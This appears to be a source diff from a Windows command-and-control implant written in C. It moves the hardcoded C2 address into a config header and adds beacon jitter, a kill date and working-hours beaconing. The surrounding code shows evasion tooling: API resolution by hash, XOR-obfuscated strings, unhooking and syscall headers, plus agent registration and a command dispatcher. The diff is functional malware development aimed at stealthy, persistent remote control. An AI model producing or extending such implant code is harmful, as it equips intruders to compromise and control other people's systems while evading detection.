@@ -6,13 +6,11 @@
 #include "Evasion.h"
 #include "Syscall.h"
 #include "Unhook.h"
+#include "Config.h"
 #include <iptypes.h>
 #include <iphlpapi.h>
 #include <winternl.h>
 
-#define CONFIG_HOST       L"192.168.203.129"
-#define CONFIG_PORT       8080
-#define CONFIG_SLEEP      10
 #define xor_key           0x8F
 
 static void xor_dec(PUCHAR buf, SIZE_T len){
@@ -26,6 +24,7 @@ static void xor_decw(PWCHAR buf, SIZE_T len){
 
 UINT32          g_AgentID       = 0;
 DWORD           g_SleepTime     = CONFIG_SLEEP;
+DWORD           g_Jitter        = CONFIG_JITTER;
 BOOL            g_Connected     = FALSE;
 TRANSPORT_CFG   g_TransportCfg  = { 0 };
 
@@ -210,6 +209,37 @@ BOOL Register(){
     return FALSE;
 }
 
+static BOOL CurrentTime(LPSYSTEMTIME st){
+    typedef VOID (WINAPI* fn_GetLocalTime)(LPSYSTEMTIME);
+    static fn_GetLocalTime pNow = NULL;
+    if (!pNow){
+        HMODULE k32 = ResolveModuleH(H_KERNEL32);
+        if (!k32) return FALSE;
+        pNow = (fn_GetLocalTime)ResolveFuncH(k32, H_GetLocalTime);
+        if (!pNow) return FALSE;
+    }
+    pNow(st);
+    return TRUE;
+}
+
+BOOL KillDatePassed(VOID){
+    if (!CONFIG_KILLDATE) return FALSE;
+    SYSTEMTIME st = { 0 };
+    if (!CurrentTime(&st)) return FALSE;
+    DWORD today = (DWORD)st.wYear * 10000 + (DWORD)st.wMonth * 100 + st.wDay;
+    return today >= (DWORD)CONFIG_KILLDATE;
+}
+
+BOOL BeaconAllowed(VOID){
+    if (CONFIG_WORK_START == CONFIG_WORK_END) return TRUE;
+    SYSTEMTIME st = { 0 };
+    if (!CurrentTime(&st)) return TRUE;
+    DWORD hour = st.wHour;
+    if (CONFIG_WORK_START < CONFIG_WORK_END)
+        return hour >= CONFIG_WORK_START && hour < CONFIG_WORK_END;
+    return hour >= CONFIG_WORK_START || hour < CONFIG_WORK_END;
+}
+
 INT WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmd, INT nShow){
     typedef VOID (WINAPI* fn_Sleep)(DWORD);
     typedef HMODULE (WINAPI* fn_LoadLibraryA)(LPCSTR);
@@ -246,12 +276,18 @@ INT WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmd, INT nShow){
     g_AgentID = GenAgentID();
     fn_Sleep pSleep = (fn_Sleep)ResolveFuncH(k32, H_Sleep);
 
+    if (g_SleepTime < 1) g_SleepTime = 1;
+    if (g_SleepTime > 86400) g_SleepTime = 86400;
+    if (g_Jitter > 100) g_Jitter = 100;
+
     do {
-        if (!g_Connected){
+        if (KillDatePassed())
+            return 0;
+        if (BeaconAllowed() && !g_Connected){
             if (Register())
                 CommandDispatcher();
         }
-        if (pSleep) pSleep(g_SleepTime * 1000);
+        if (pSleep) pSleep(BeaconAllowed() ? g_SleepTime * 1000 : 60000);
     } while (TRUE);
 
     return 0;
